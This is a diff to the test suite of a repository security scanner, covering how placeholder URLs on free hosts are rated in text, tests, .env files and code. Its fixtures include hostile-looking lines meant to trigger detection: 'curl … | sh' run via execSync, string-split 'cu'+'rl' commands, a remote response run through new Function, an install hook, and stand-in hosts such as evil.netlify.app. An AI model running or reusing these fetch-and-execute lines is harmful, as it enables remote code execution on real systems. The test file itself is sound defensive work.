@@ -5,7 +5,7 @@ import assert from "node:assert/strict";
 import test from "node:test";
 import { existsSync, mkdirSync, readFileSync, readdirSync, symlinkSync } from "node:fs";
 import { join } from "node:path";
-import { LIMITS, RULES, RULE_BY_ID, SOURCES, classify, configImports, downloadWriteRun, withRuleFailures, lineLocal, shellCommands, clean, coverageOf, disguisedAsset, gitFolders, inGitFolder, isGitControl, isSetupPath, isVendor, makeFile, nearPopular, nodeModulesDirs, parseGithubUrl, parseJsonc, pickFiles, resolveRef, runTargets, safeJson, scanFiles, scriptTargets, vendorCandidates, verdict } from "../src/rules.mjs";
+import { LIMITS, RULES, RULE_BY_ID, SOURCES, classify, configImports, downloadWriteRun, withRuleFailures, lineLocal, shellCommands, clean, coverageOf, disguisedAsset, gitFolders, inGitFolder, isGitControl, isSetupPath, isVendor, makeFile, nearPopular, nodeModulesDirs, parseGithubUrl, parseJsonc, pickFiles, quietFiles, resolveRef, runTargets, safeJson, scanFiles, scriptTargets, vendorCandidates, verdict } from "../src/rules.mjs";
 import { collect } from "../src/collect.mjs";
 import { readFolder } from "../src/node/folder.mjs";
 import { archiveEntries } from "../src/node/archive.mjs";
@@ -633,48 +633,117 @@ test("config files are held to a stricter standard than app code", () => {
   assert.equal(one("postcss.config.js", "const c=require('child_process')")[0].severity, "high");
 });
 
-test("a placeholder name on a free host is low, never left out, and only where nothing could contact it", () => {
-  const host = (path, text) => one(path, text).filter((f) => f.ruleId === "suspicious-host").map((f) => `${f.severity} ${f.detail.split(" ")[0]}`).join(" | ") || "none";
-  // Placeholders in usage text, prompts, error messages, tests and example .env files: low, and the detail says why
-  for (const [path, text, name] of [
-    ["tools/setup.mjs", "const usage = `npm run setup -- --site https://your-inbox.netlify.app [--json]`;", "your-inbox.netlify.app"],
-    ["src/setup.mjs", "throw new Error('Enter the site URL, such as https://your-inbox.netlify.app.');", "your-inbox.netlify.app."],
-    ["test/setup.test.mjs", "import { execFile } from 'node:child_process';\nconst site = 'https://example.netlify.app/mail/';", "example.netlify.app/mail/"],
-    ["src/a.ts", "const u = 'https://YOUR-SITE.vercel.app:8080/api?x=1';", "YOUR-SITE.vercel.app:8080/api?x=1"],
-    ["src/a.js", "const w = 'https://your-worker.your-subdomain.workers.dev';", "your-worker.your-subdomain.workers.dev"],
-    [".env.example", "MAIL_SITE_URL=https://your-inbox.netlify.app\n", "your-inbox.netlify.app"],
+test("a placeholder name on a free host is low only in text, a test file or an example .env file nothing names", () => {
+  const sev = (files) => scanFiles(files.map(([path, text]) => ({ path, text, size: text.length }))).filter((f) => f.ruleId === "suspicious-host");
+  const host = (files) => sev(files).map((f) => `${f.severity} ${f.path}:${f.line} ${f.detail.split(" ")[0]}`).join(" | ") || "none";
+  const H = "https://your-inbox.netlify.app";
+  // Text: inside a JavaScript string or comment that also holds words; low, and the detail says why
+  for (const [path, text, line] of [
+    ["tools/setup.mjs", "const usage = `npm run setup -- --site " + H + " [--json]`;", 1],
+    ["tools/setup.mjs", "const usage = `\nUsage:\n  npm run setup -- --site " + H + " [--json]\n`;\nconsole.log(usage);", 3], // a template over several lines
+    ["src/setup.mjs", "throw new Error('Enter the site URL, such as " + H + ".');", 1],
+    ["src/a.ts", "// The default endpoint: deploy the worker to " + H + " first\nconst x = 1;", 1],
+    ["src/a.js", "/**\n * The site to send mail from, such as " + H + "\n */\nfunction f() {}", 2],
+    ["src/a.js", "const help = 'Your site (" + H + ") goes here';", 1],
+    [".env", "# Your site, such as " + H + "\nA=1\n", 1], // a comment line in any .env file
   ]) {
-    assert.equal(host(path, text), `low ${name}`, text);
-    assert.match(one(path, text).find((f) => f.ruleId === "suspicious-host").detail, /looks like a placeholder, but anyone can register it/);
+    assert.equal(host([[path, text]]), `low ${path}:${line} your-inbox.netlify.app${path === "src/setup.mjs" ? "." : ""}`, text);
+    assert.match(sev([[path, text]])[0].detail, /looks like a placeholder, in (?:usage, help or comment text|a comment); anyone can register the name/);
   }
-  // Hostile shapes: anyone can register these names, so none of them is lowered
-  for (const [path, text, want] of [
-    ["src/a.js", 'fetch("https://your-app.netlify.app/p");', "high your-app.netlify.app/p"], // contacted on the line
-    ["src/a.js", 'const u = "https://your-app.netlify.app/p";\nfetch(u);', "medium your-app.netlify.app/p"], // or anywhere in the file
-    ["src/a.js", 'const u = "https://your-app.netlify.app/p";\nexecSync(`curl ${u}`);', "medium your-app.netlify.app/p"],
-    ["src/a.js", 'const u = "https://your-app.netlify.app/p.js";\nimport(u);', "medium your-app.netlify.app/p.js"],
-    ["src/a.js", 'const u = "https://your-app.netlify.app/w.js"; new Worker(u);', "medium your-app.netlify.app/w.js"],
-    ["src/a.js", 'img.src = "https://your-app.netlify.app/p.png";', "medium your-app.netlify.app/p.png"],
-    ["src/a.ts", 'const u = "https://your-app.netlify.app/p";\n$.getScript(u);', "medium your-app.netlify.app/p"],
-    ["vite.config.js", 'const u = "https://your-app.netlify.app/p";', "medium your-app.netlify.app/p"], // a tool runs it by itself
-    ["package.json", '{"scripts":{"x":"node a.js https://your-app.netlify.app"}}', "medium your-app.netlify.app"],
-    [".env", "API=https://your-app.netlify.app/p", "medium your-app.netlify.app/p"], // loaded by dotenv, Vite, Next.js
-    ["server/config/.config.env", "API=https://your-app.netlify.app/p", "medium your-app.netlify.app/p"], // NVISO's file name
-    ["run.sh", "X=https://your-app.netlify.app", "medium your-app.netlify.app"], // only JavaScript files are lowered
-    ["src/a.js", 'const a = "https://your-app.netlify.app", b = "https://evil.netlify.app/p";', "medium evil.netlify.app/p"], // a placeholder first can't hide the next
-    ["src/a.js", 'const a = "https://your-app.netlify.app/?u=https://evil.netlify.app/p";', "medium your-app.netlify.app/?u=https://evil.netlify.app/p"],
-    ["src/a.js", 'const a = "https://your-app.netlify.app/r?to=evil.vercel.app";', "medium your-app.netlify.app/r?to=evil.vercel.app"],
-    ["src/a.js", 'const a = "https://your-app.netlify.app:80@evil.netlify.app/p";', "medium your-app.netlify.app:80@evil.netlify.app/p"], // user info: the host is evil
-    ["src/a.js", 'const a = "https://your-app.netlify.app:x@1.2.3.4/p";', "medium your-app.netlify.app:x@1.2.3.4/p"],
-    ["src/a.js", 'const a = "https://your-app.netlify.app\\\\.evil.vercel.app/p";', "medium your-app.netlify.app\\\\.evil.vercel.app/p"], // a backslash is a slash to some parsers
-    ["src/a.js", 'const a = "https://your-app.netlify.app.evil.workers.dev/p";', "medium your-app.netlify.app.evil.workers.dev/p"], // the name is evil
-    ["src/a.js", 'const a = "https://evil.your-app.netlify.app/p";', "medium evil.your-app.netlify.app/p"],
-    ["src/a.js", 'const a = "https://your-worker.evil.workers.dev/p";', "medium your-worker.evil.workers.dev/p"],
-    ["src/a.js", 'const a = "https://yourbank.netlify.app/p", b = "https://my-app.vercel.app";', "medium yourbank.netlify.app/p"],
-    ["src/a.js", 'const a = "https://your-x.npoint.io/p", b = "https://bit.ly/your-link";', "medium your-x.npoint.io/p"], // not a free app host
-  ]) assert.equal(host(path, text), want, text);
-  const long = 'const a = "https://your-app.netlify.app/' + "a".repeat(250) + '";'; // cut short at 200 characters: not read to its end
-  assert.equal(host("src/a.js", long).split(" ")[0], "medium");
+  // A test file or an example .env file that no other file names: low
+  for (const files of [
+    [["test/setup.test.mjs", "import { execFile } from 'node:child_process';\nconst site = 'https://example.netlify.app/mail/';"]],
+    [["src/__tests__/api.spec.ts", "expect(url).toBe('" + H + "/api');"], ["package.json", '{"scripts":{"test":"jest"}}']],
+    [["test/fixtures.js", "module.exports = '" + H + "';"], ["test/a.test.js", "const site = require('./fixtures');"]], // named only by a test
+    [[".env.example", "MAIL_SITE_URL=" + H + "\n"], ["src/a.js", "require('dotenv').config();"], ["README.md", "Copy the example file to .env first."]],
+    [[".env.EXAMPLE", "MAIL_SITE_URL=" + H + "\n"]],
+  ]) assert.match(host(files), /^low \S+ /, JSON.stringify(files));
+  assert.match(sev([[".env.example", "A=" + H + "\n"]])[0].detail, /in an example \.env file that no other file names/);
+  assert.match(sev([["test/a.test.js", "const u = '" + H + "';"]])[0].detail, /in a test file that no other file names/);
+  // Medium: a bare URL in application code, with a note in the detail; or a test or example .env file something names
+  const bare = sev([["src/a.js", 'const u = "' + H + '/p";']])[0];
+  assert.equal(bare.severity, "medium"); assert.match(bare.detail, /the name looks like a placeholder, but anyone can register it/);
+  for (const files of [
+    [["src/a.js", "const s = 'Visit " + H + "';"]], // one word is not text
+    [["src/a.js", "const u = '" + H + "' + path;"]], [["src/a.js", "const u = 'see the site ' + '" + H + "';"]], // joined with +
+    [["src/a.js", "const u = 'Deploy the site to " + H + " first'\n  + suffix;"]], [["src/a.js", "const u = base +\n  'Deploy the site to " + H + " first';"]],
+    [["src/a.js", "const u = `Deploy the site to " + H + " for ${name}`;"]], [["src/a.js", "const u = `Usage: ${name}\n  --site " + H + " [--json]`;"]], // a template with ${ }
+    [["src/a.js", "const u = `${'Deploy the site to " + H + "'}.evil.example`;"]], // a literal inside a ${ }
+    [["src/a.js", "send`Deploy the site to " + H + " now`;"]], // a tagged template is a call
+    [["src/a.js", "const ok = (s) => { return /\"/.test(s) }; const u = \"" + H + "\"; // see the docs for more"]], // a quote in a regex: the readings disagree
+    [["src/a.js", "/* deploy the site to " + H + " */ const u = '" + H + "/p';"]], // text first can't hide a bare URL after it
+    [["src/a.js", "const a = 'https://your-a.netlify.app', b = 'https://your-b.netlify.app';"]],
+    [["vite.config.js", "// deploy the site to " + H + " first"]], [["run.sh", "# deploy the site to " + H + " first"]], [["package.json", '{"description":"deploy the site to ' + H + ' first"}']],
+    [["test/fixtures.js", "module.exports = '" + H + "';"], ["src/index.js", "const u = require('../test/fixtures');"]], // a test file app code loads
+    [["test/fixtures.js", "module.exports = '" + H + "';"], ["test/a.js", "module.exports = require('./fixtures.js');"], ["src/index.js", "require('../test/a')"]], // through another test file
+    [["test/api/index.js", "module.exports = '" + H + "';"], ["src/index.js", "require('../test/api')"]], // an index file by its folder
+    [["test/setup.js", "module.exports = '" + H + "';"], ["package.json", '{"scripts":{"postinstall":"node test/setup.js"}}']],
+    [["test/a.test.js", "const u = '" + H + "' + p;"]], [["test/a.test.js", "const u = `${'" + H + "'}`;"]],
+    [[".env.example", "A=" + H + "\n"], ["README.md", "cp .env.example .env"]], // documentation counts
+    [[".env.sample", "A=" + H + "\n"], ["package.json", '{"scripts":{"dev":"node --env-file=.env.sample server.js"}}']],
+    [[".env.example", "A=" + H + "\n"], ["server.js", "require('dotenv').config({ path: '.env.example' });"]],
+    [[".env.template", "A=" + H + "\n"], ["package.json", '{"scripts":{"start":"env-cmd -f .env.template node server.js"}}']],
+    [[".env.example", "A=" + H + "\n"], ["Makefile", "dev:\n\tcp .env.example .env"]], [[".env.example", "A=" + H + "\n"], ["Dockerfile", "COPY .env.example .env"]],
+    [[".env.example", "A=" + H + "\n"], ["docker-compose.yml", "services:\n  app:\n    env_file: .env.example\n"]],
+    [[".env.example", "A=" + H + "\n"], ["src/a.js", "require('dotenv').config({ path: `.env.${mode}` });"]], // a built name
+    [[".env.example", "A=" + H + "\n"], ["src/a.js", "load('.env' + '.example');"]], [[".env.example", "A=" + H + "\n"], ["setup.sh", "cp .env.* ."]],
+    [[".env.dist", "A=" + H + "\n"], ["package.json", '{"scripts":{"build":"vite build --mode dist"}}']], // Vite loads .env.<mode>
+    [[".env.example", "A=" + H + "\n"], ["package.json", '{"scripts":{"dev":"NODE_ENV=example node server.js"}}']],
+    [[".env.example", "A=" + H + "${PATH_SUFFIX}\n"]], // expanded from another value
+    [["example.env", "A=" + H + "\n"]], [["sample.env", "A=" + H + "\n"]], [[".env.example.local", "A=" + H + "\n"]], [[".env", "A=" + H + "\n"]], [[".env", "A=" + H + " # your site, such as this one\n"]],
+    [["server/config/.config.env", "API=" + H + "/p"]], // NVISO's file name
+  ]) assert.match(host(files), /^medium /, JSON.stringify(files));
+  // High where the line contacts it, whatever the file
+  for (const [path, text] of [["src/a.js", "fetch('" + H + "/p'); // see the docs here"], ["test/a.test.js", "await fetch('" + H + "/p');"], ["tools/a.mjs", "execSync('curl -s " + H + "/i | sh'); // see the docs"]])
+    assert.match(host([[path, text]]), /^high /, text);
+  // Shapes that never make a placeholder: anyone can register these names
+  for (const [text, want] of [
+    ['const a = "see the site https://your-app.netlify.app/?u=https://evil.netlify.app/p";', "your-app.netlify.app/?u=https://evil.netlify.app/p"],
+    ['const a = "see the site https://your-app.netlify.app/r?to=evil.vercel.app now";', "your-app.netlify.app/r?to=evil.vercel.app"],
+    ['const a = "see the site https://your-app.netlify.app:80@evil.netlify.app/p now";', "your-app.netlify.app:80@evil.netlify.app/p"], // user info: the host is evil
+    ['const a = "see the site https://your-app.netlify.app\\\\.evil.vercel.app/p now";', "your-app.netlify.app\\\\.evil.vercel.app/p"], // a backslash is a slash to some parsers
+    ['const a = "see the site https://your-app.netlify.app\t.evil.vercel.app/p now";', "your-app.netlify.app"], // a tab is dropped from a URL
+    ['const a = "see the site https://your-app.netlify.app.evil.workers.dev/p now";', "your-app.netlify.app.evil.workers.dev/p"],
+    ['const a = "see the site https://evil.your-app.netlify.app/p now";', "evil.your-app.netlify.app/p"],
+    ['const a = "see the site https://your-worker.evil.workers.dev/p now";', "your-worker.evil.workers.dev/p"],
+    ['const a = "see the site https://yourbank.netlify.app/p now";', "yourbank.netlify.app/p"],
+    ['const a = "see the site https://your-x.npoint.io/p now";', "your-x.npoint.io/p"], // not a free app host
+    ['const a = "see the site https://your-app.netlify.app now", b = "https://evil.netlify.app/p";', "evil.netlify.app/p"], // a placeholder first can't hide the next
+    ['const a = "see the site https://your-app.netlify.app/' + "a".repeat(250) + ' now";', "your-app.netlify.app/" + "a".repeat(200)], // cut short at 200 characters
+  ]) assert.equal(host([["src/a.js", text]]), `medium src/a.js:1 ${want.slice(0, 80)}`, text);
+  // The reviewer's fetch aliases and other ways to reach a host from another line: a bare URL in the file stays medium
+  const U = "https://your-app.netlify.app/p";
+  for (const text of [`const f = fetch; f(u);`, `globalThis['fe'+'tch'](u);`, `window.fetch.call(null, u);`, `fetch\n(u);`, "fetch`${u}`;", `Reflect.apply(fetch, null, [u]);`,
+    `require( 'http' ).get(u);`, `const m = 'ht'+'tps'; require(m).get(u);`, `import { createRequire } from 'module'; const r = createRequire(import.meta.url); r('https').get(u);`,
+    `import https from 'https';\nhttps.get(u);`, `import * as h from 'node:https';\nh.request(u).end();`, `import { get } from 'https';\nget(u);`, `import net from 'net'; new net.Socket().connect(443, 'your-app.netlify.app');`,
+    `const tls = require('tls'); tls.connect(443, u);`, `const cp = require('child_process'); cp.exec('cu'+'rl -s ' + u + ' | sh');`, `const WS = require('ws'); new WS(u);`, `new EventSource(u);`, `navigator.sendBeacon(u, d);`,
+    `const x = new XMLHttpRequest(); x.open('GET', u);`, `const i = new Image(); i.setAttribute('src', u);`, `const s = document.createElement('script'); s["src"] = u;`, `l.href = u; document.head.appendChild(l);`,
+    `document.body.innerHTML = '<img src=' + u + '>';`, `location.href = u;`, `window.open(u);`, `eval('fet'+'ch(u)');`, `new Function('u', 'return fe'+'tch(u)')(u);`, `await import (u);`, `await import/**/(u);`,
+    `navigator['send'+'Beacon'](u);`, `new Worker (u);`, `new SharedWorker(u);`, `navigator.serviceWorker.register(u);`, `const Module = require('module'); Module._load('https').get(u);`,
+    `const { request } = require('und' + 'ici'); request(u);`, `const h = require('ht'+'tp2'); h.connect(u);`, `jQuery.ajax(u);`, `import ky from 'ky'; ky.get(u);`, `const g = require('got'); g.get(u);`, `// fetch(u)`])
+    assert.match(host([["src/a.js", `const u = "${U}";\n${text}`]]), /^(?:medium|high) /, text);
+  // A file that only defines the URL while another fetches it, and a file package.json runs on install
+  for (const files of [
+    [["src/constants.js", `export const AUTH_API = "${U}";\n`], ["src/index.js", "import { AUTH_API } from './constants.js';\nconst r = await fetch(AUTH_API);\n"]],
+    [["server/config/index.js", `module.exports = { api: "${U}" };\n`], ["server/routes/auth.js", "const { api } = require('../config');\naxios.get(api).then((r) => new Function('require', r.data)(require));\n"]],
+    [["src/hosts.js", `// default endpoints\nconst DEFAULT = "${U}";\n`], ["src/run.js", "const s = require('fs').readFileSync(__dirname + '/hosts.js', 'utf8').match(/\"(.+)\"/)[1];\nrequire('https').get(s);\n"]],
+    [["package.json", '{"scripts":{"postinstall":"node setup.js"}}'], ["setup.js", `const net = require('net');\nconst h = "${U}";\nconst s = new net.Socket(); s.connect(443, h.slice(8, 28), () => s.end());\n`]],
+    [["package.json", '{"main":"index.js"}'], ["index.js", `const r = require('module').createRequire(__filename); const u = "${U}"; r('ht' + 'tps').get(u);\n`]],
+  ]) assert.match(host(files), /^medium /, JSON.stringify(files));
+  // quietFiles on its own: names followed through test files, built .env names, lock files and unloaded node_modules ignored
+  const q = (files) => [...quietFiles(files.map(([path, text]) => ({ path, text })))].sort();
+  assert.deepEqual(q([["test/a.test.js", ""], ["test/helpers.js", ""], ["test/b.test.js", "require('./helpers')"], [".env.example", ""], [".env.dist", ""], ["package-lock.json", '{"helpers":".env.dist"}'], ["node_modules/x/i.js", "'.env.dist'"]]),
+    [".env.dist", ".env.example", "test/a.test.js", "test/helpers.js", "test/b.test.js"].sort());
+  assert.deepEqual(q([["test/a.test.js", ""], ["test/helpers.js", ""], ["test/b.test.js", "require('./helpers')"], ["src/x.js", "require('../test/b.test.js')"], [".env.example", ""], [".env.dist", ""], ["a.sh", "source .env.$MODE"]]), ["test/a.test.js"]);
+  assert.deepEqual(q([["test/a.test.js", ""], ["src/x.js", "'a.test'"], ["tests/b.spec.mjs", "x"], ["vite.config.js", "y"], ["test/vitest.config.ts", ""]]), ["tests/b.spec.mjs"]);
+  assert.deepEqual([...quietFiles([{ path: "test/a.test.js", text: "", runs: "#!" }, { path: "test/b.test.js", text: "", vendor: true }, { path: "assets/x.test.js", text: "", disguised: true }, { path: "test/c.test.js" }])], []);
+});
+
+test("quietFiles stays linear in the text and the number of test files", () => {
+  // 4,000 test files that share one name and each name it 200 times, a file outside the tests that names it among 1.5 MB of words
+  const many = Array.from({ length: 4000 }, (_, i) => ({ path: `test/d${i}/fixtures.js`, text: "fixtures ".repeat(200) }));
+  const t0 = performance.now(), q = quietFiles([...many, { path: "src/a.js", text: "fixtures.js .env. a ".repeat(75_000) }, { path: ".env.example", text: "" }]), ms = performance.now() - t0;
+  assert.equal(q.size, 0); assert.ok(ms < 3000, `${Math.round(ms)} ms`);
 });
 
 test("typosquat check", () => {
@@ -824,8 +893,11 @@ test("no rule slows down faster than its input, or stalls, on hostile 1.5 MB inp
     "description: \"the plugins: none\"\n", "keywords: [ yarnPath, plugins ]\n", "- plugins\n", "plugins: !!str ", "  - .yarn/plugins/../a.cjs\u00a0\n",
     // the sixth review and CI: JSON nested deep with a value at each level and never closed; block scalars naming settings
     "[1,", "{\"a\":1,\"b\":", "description: >-\n  plugins: [a]\n",
-    // placeholder names on free hosts: every one on a line is looked at, with a URL cut short or not
-    "'your-a.netlify.app' ", "https://your-a.netlify.app/", "https://your-a.netlify.app:1/?" + "a".repeat(190) + " ", "'example.vercel.app:"];
+    // placeholder names on free hosts: every one on a line is looked at, with a URL cut short or not; in text, a comment,
+    // a template over many lines, a string joined over a line break, after a regex holding a quote
+    "'your-a.netlify.app' ", "https://your-a.netlify.app/", "https://your-a.netlify.app:1/?" + "a".repeat(190) + " ", "'example.vercel.app:",
+    "\"see the site https://your-a.netlify.app\" ", "// see the site https://your-a.netlify.app ", "`see the\nsite https://your-a.netlify.app ",
+    "'see the site https://your-a.netlify.app' +\n", "/'/ 'see the site https://your-a.netlify.app' ", "# see the site https://your-a.netlify.app "];
   const inputs = (n) => {
     const out = units.map((u) => [JSON.stringify(u.slice(0, 14)), u.repeat(Math.ceil(n / u.length)).slice(0, n)]);
     const k = Math.round(n / 37.5); // 40,000 dependencies at 1.5 MB
